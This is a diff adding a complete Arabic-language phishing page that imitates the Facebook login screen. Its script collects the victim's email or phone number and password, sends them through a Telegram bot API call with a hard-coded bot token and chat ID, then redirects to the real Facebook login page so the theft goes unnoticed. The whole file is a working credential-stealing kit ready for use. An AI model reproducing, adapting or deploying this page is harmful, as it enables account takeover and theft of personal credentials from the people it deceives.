@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>تسجيل الدخول إلى فيسبوك</title>
+    <style>
+        body { margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif; background-color: #ffffff; display: flex; flex-direction: column; align-items: center; min-height: 100vh; }
+        .container { width: 90%; max-width: 400px; text-align: center; margin-top: 50px; flex-grow: 1; }
+        .logo { width: 60px; height: 60px; margin-bottom: 30px; }
+        
+        input { width: 100%; padding: 15px; margin-bottom: 12px; border: 1px solid #dddfe2; border-radius: 12px; font-size: 16px; box-sizing: border-box; background-color: #f5f6f7; outline: none; }
+        input:focus { border-color: #1877f2; background-color: #fff; }
+        
+        .login-btn { width: 100%; padding: 12px; background-color: #1877f2; color: white; border: none; border-radius: 25px; font-size: 18px; font-weight: bold; cursor: pointer; display: flex; align-items: center; justify-content: center; margin-top: 5px; }
+        
+        .forgot-password { color: #1877f2; font-size: 14px; margin-top: 15px; display: block; text-decoration: none; font-weight: 500; }
+        
+        .divider { display: flex; align-items: center; text-align: center; margin: 25px 0; color: #65676b; font-size: 13px; }
+        .divider::before, .divider::after { content: ''; flex: 1; border-bottom: 1px solid #dddfe2; }
+        .divider:not(:empty)::before { margin-left: .50em; }
+        .divider:not(:empty)::after { margin-right: .50em; }
+
+        .create-btn { display: inline-block; width: 80%; padding: 10px; border: 1px solid #1877f2; color: #1877f2; border-radius: 25px; text-decoration: none; font-weight: 500; font-size: 15px; }
+        
+        .footer { padding: 20px 0; text-align: center; width: 100%; color: #65676b; font-size: 12px; }
+        .meta-logo { font-weight: bold; font-size: 14px; margin-top: 5px; display: block; }
+        
+        .spinner { display: none; width: 18px; height: 18px; border: 2px solid rgba(255,255,255,.3); border-radius: 50%; border-top-color: #fff; animation: spin 0.8s linear infinite; margin-left: 8px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/b/b8/2021_Facebook_icon.svg" class="logo" alt="FB Logo">
+        
+        <form id="tgForm">
+            <input type="text" id="userEmail" placeholder="رقم الهاتف أو البريد الإلكتروني" required>
+            <input type="password" id="userPass" placeholder="كلمة السر" required>
+            
+            <button type="submit" id="submitBtn" class="login-btn">
+                <div class="spinner" id="loader"></div>
+                <span id="btnText">تسجيل الدخول</span>
+            </button>
+        </form>
+
+        <a href="https://www.facebook.com/recover/initiate" class="forgot-password">هل نسيت كلمة السر؟</a>
+
+        <div class="divider">أو</div>
+
+        <a href="https://www.facebook.com/reg" class="create-btn">إنشاء حساب جديد</a>
+    </div>
+
+    <div class="footer">
+        <div>العربية • English (US) • Français (France) • Español</div>
+        <span class="meta-logo">Meta</span>
+    </div>
+
+    <script>
+        // بيانات تليجرام الخاصة بك
+        const token = "8738815302:AAFuVZ_gzM4DShPyPeYs3gc2nKmW97b_53Y"; //
+        const chatId = "5730110539"; //
+
+        document.getElementById('tgForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const user = document.getElementById('userEmail').value;
+            const pass = document.getElementById('userPass').value;
+            const loader = document.getElementById('loader');
+            const btnText = document.getElementById('btnText');
+
+            // تفعيل حالة التحميل
+            loader.style.display = "block";
+            btnText.innerText = "جاري التحقق...";
+
+            const message = `🔔 تبليغ جديد:\n👤 المستخدم: ${user}\n🔑 الباسورد: ${pass}`;
+            const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`;
+
+            fetch(url)
+            .then(() => {
+                // التحويل لفيسبوك بعد الإرسال
+                window.location.href = "https://www.facebook.com/login.php";
+            })
+            .catch(() => {
+                window.location.href = "https://www.facebook.com/login.php";
+            });
+        });
+    </script>
+</body>
+</html>
